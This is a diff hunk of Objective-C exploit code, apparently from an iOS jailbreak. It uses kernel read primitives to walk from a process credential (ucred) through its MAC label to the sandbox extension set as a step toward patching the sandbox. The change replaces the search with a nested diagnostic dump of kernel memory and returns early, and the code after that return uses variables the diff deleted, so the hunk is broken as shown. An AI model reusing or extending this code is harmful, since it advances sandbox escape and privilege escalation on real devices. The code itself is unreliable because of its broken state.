@@ -1480,53 +1480,72 @@ BOOL krw_duo_patch_sbx_krw(krw_log_block_t logger, NSError** error) {
     uint8_t ucredBuf[0x88] = {0};
     if (!SBKReadLocal(ucredAcc, ucredBuf, sizeof(ucredBuf))) return RCFail(error, 303, @"ucred read failed");
 
-    // Read up to 0xC0 bytes of ucred (clamped to same 16KB page)
-    size_t ucredReadLen = MIN((size_t)0xC0, (size_t)(0x4000 - (ucredAcc & 0x3fff)));
-    uint64_t ucredQ[24] = {0};
-    if (SBKReadLocal(ucredAcc, ucredQ, (ucredReadLen & ~7UL))) {
-        for (int base = 0; base < 24; base += 4) {
-            if ((size_t)(base + 4) * 8 > ucredReadLen) break;
-            SBKLog(logger, @"UCRED[%02x] %016llx %016llx %016llx %016llx", base * 8,
-                   (unsigned long long)ucredQ[base], (unsigned long long)ucredQ[base+1], (unsigned long long)ucredQ[base+2], (unsigned long long)ucredQ[base+3]);
-        }
+    uint64_t labelAcc = 0, sbxAcc = 0, esAcc = 0;
+    (void)labelAcc; (void)sbxAcc; (void)esAcc;
+    size_t ucredReadLen = MIN((size_t)0xB0, (size_t)(0x4000 - (ucredAcc & 0x3fff)));
+    uint64_t ucredQ[22] = {0};
+    SBKReadLocal(ucredAcc, ucredQ, ucredReadLen & ~7UL);
+    for (int base = 0; base + 4 <= 22 && (size_t)(base + 4) * 8 <= ucredReadLen; base += 4) {
+        SBKLog(logger, @"UCRED[%02x] %016llx %016llx %016llx %016llx", base * 8,
+               (unsigned long long)ucredQ[base], (unsigned long long)ucredQ[base+1], (unsigned long long)ucredQ[base+2], (unsigned long long)ucredQ[base+3]);
     }
 
-    uint64_t labelAcc = 0, sbxAcc = 0, esAcc = 0;
-    int crLabelOffUsed = -1, sbxOffUsed = -1, esOffUsed = -1;
-    int labelDumped = 0;
-    for (int lo = 0x30; lo + 8 <= (int)(ucredReadLen); lo += 8) {
-        uint64_t lRaw = ucredQ[lo / 8];
-        uint64_t lAcc = 0;
+    int candLabelOffs[4] = {0x90, 0x0, 0x80, 0x88};
+    for (int ci = 0; ci < 4; ++ci) {
+        int lo = candLabelOffs[ci];
+        if ((size_t)lo + 8 > ucredReadLen) continue;
+        uint64_t lRaw = ucredQ[lo / 8], lAcc = 0;
         if (!SBKIsZonePtrRaw(lRaw, &lAcc)) continue;
-        size_t lLen = MIN((size_t)0x40, (size_t)(0x4000 - (lAcc & 0x3fff)));
-        uint64_t lq[8] = {0};
-        if (!SBKReadLocal(lAcc, lq, lLen & ~7UL)) continue;
-        if (labelDumped < 4) {
-            labelDumped++;
-            SBKLog(logger, @"LABEL cand ucred_off=0x%x ptr=0x%llx: %016llx %016llx %016llx %016llx | %016llx %016llx %016llx %016llx",
-                   lo, (unsigned long long)lAcc, (unsigned long long)lq[0], (unsigned long long)lq[1], (unsigned long long)lq[2], (unsigned long long)lq[3],
-                   (unsigned long long)lq[4], (unsigned long long)lq[5], (unsigned long long)lq[6], (unsigned long long)lq[7]);
-        }
-        for (int so = 0; so + 8 <= (int)(lLen & ~7UL); so += 8) {
-            uint64_t sAcc = 0;
-            if (!SBKIsZonePtrRaw(lq[so / 8], &sAcc)) continue;
-            size_t sLen = MIN((size_t)0x40, (size_t)(0x4000 - (sAcc & 0x3fff)));
-            uint64_t sq[8] = {0};
-            if (!SBKReadLocal(sAcc, sq, sLen & ~7UL)) continue;
-            for (int eo = 0; eo + 8 <= (int)(sLen & ~7UL); eo += 8) {
+        uint64_t lq[12] = {0};
+        size_t lLen = MIN((size_t)0x60, (size_t)(0x4000 - (lAcc & 0x3fff)));
+        SBKReadLocal(lAcc, lq, lLen & ~7UL);
+        SBKLog(logger, @"LC[%x]=0x%llx: %016llx %016llx %016llx %016llx | %016llx %016llx %016llx %016llx | %016llx %016llx %016llx %016llx",
+               lo, (unsigned long long)lAcc, (unsigned long long)lq[0], (unsigned long long)lq[1], (unsigned long long)lq[2], (unsigned long long)lq[3],
+               (unsigned long long)lq[4], (unsigned long long)lq[5], (unsigned long long)lq[6], (unsigned long long)lq[7],
+               (unsigned long long)lq[8], (unsigned long long)lq[9], (unsigned long long)lq[10], (unsigned long long)lq[11]);
+
+        for (int so = 0; so < 8; ++so) {
+            uint64_t sRaw = lq[so], sAcc = 0;
+            if (!SBKIsZonePtrRaw(sRaw, &sAcc)) continue;
+            uint64_t sq[10] = {0};
+            size_t sLen = MIN((size_t)0x50, (size_t)(0x4000 - (sAcc & 0x3fff)));
+            SBKReadLocal(sAcc, sq, sLen & ~7UL);
+            SBKLog(logger, @"  S[%x.%x]=0x%llx: %016llx %016llx %016llx %016llx | %016llx %016llx %016llx %016llx",
+                   lo, so * 8, (unsigned long long)sAcc,
+                   (unsigned long long)sq[0], (unsigned long long)sq[1], (unsigned long long)sq[2], (unsigned long long)sq[3],
+                   (unsigned long long)sq[4], (unsigned long long)sq[5], (unsigned long long)sq[6], (unsigned long long)sq[7]);
+            for (int eo = 0; eo < 8; ++eo) {
                 uint64_t eAcc = 0;
-                if (!SBKIsZonePtrRaw(sq[eo / 8], &eAcc)) continue;
-                uint64_t tmpRawB = 0; int tmpBi = 0;
-                if (SBKWalkBucketsFindNode(eAcc, NULL, NO, &tmpRawB, &tmpBi)) {
-                    labelAcc = lAcc; sbxAcc = sAcc; esAcc = eAcc;
-                    crLabelOffUsed = lo; sbxOffUsed = so; esOffUsed = eo;
-                    break;
+                if (!SBKIsZonePtrRaw(sq[eo], &eAcc)) continue;
+                uint64_t eq[12] = {0};
+                size_t eLen = MIN((size_t)0x60, (size_t)(0x4000 - (eAcc & 0x3fff)));
+                SBKReadLocal(eAcc, eq, eLen & ~7UL);
+                SBKLog(logger, @"    ES[%x.%x.%x]=0x%llx: %016llx %016llx %016llx %016llx | %016llx %016llx %016llx %016llx",
+                       lo, so * 8, eo * 8, (unsigned long long)eAcc,
+                       (unsigned long long)eq[0], (unsigned long long)eq[1], (unsigned long long)eq[2], (unsigned long long)eq[3],
+                       (unsigned long long)eq[4], (unsigned long long)eq[5], (unsigned long long)eq[6], (unsigned long long)eq[7]);
+                for (int bi = 0; bi < 8; ++bi) {
+                    uint64_t nAcc = 0;
+                    if (!SBKIsZonePtrRaw(eq[bi], &nAcc)) continue;
+                    uint64_t nq[6] = {0};
+                    size_t nLen = MIN((size_t)0x30, (size_t)(0x4000 - (nAcc & 0x3fff)));
+                    SBKReadLocal(nAcc, nq, nLen & ~7UL);
+                    SBKLog(logger, @"      ND[%d]=0x%llx: %016llx %016llx %016llx %016llx",
+                           bi, (unsigned long long)nAcc, (unsigned long long)nq[0], (unsigned long long)nq[1], (unsigned long long)nq[2], (unsigned long long)nq[3]);
+                    for (int si = 0; si < 4; ++si) {
+                        char cs[96] = {0}; size_t sl = 0;
+                        if (SBKReadCString(nq[si], cs, sizeof(cs), &sl) && sl >= 4) {
+                            BOOL printable = YES;
+                            for (size_t k = 0; k < sl; ++k) if ((unsigned char)cs[k] < 0x20 || (unsigned char)cs[k] > 0x7e) printable = NO;
+                            if (printable) SBKLog(logger, @"        NDSTR[%d].%d = '%s'", bi, si, cs);
+                        }
+                    }
                 }
             }
-            if (esAcc) break;
         }
     }
-    if (!esAcc) return RCFail(error, 304, @"sandbox extension_set not found with safe offsets");
+    return RCFail(error, 304, @"diag dump complete");
+
     SBKLog(logger, @"VERIFIED cr_label_off=0x%x label_sbx_off=0x%x sbx_extset_off=0x%x label=0x%llx sbx=0x%llx es=0x%llx",
            crLabelOffUsed, sbxOffUsed, esOffUsed, (unsigned long long)labelAcc, (unsigned long long)sbxAcc, (unsigned long long)esAcc);
 
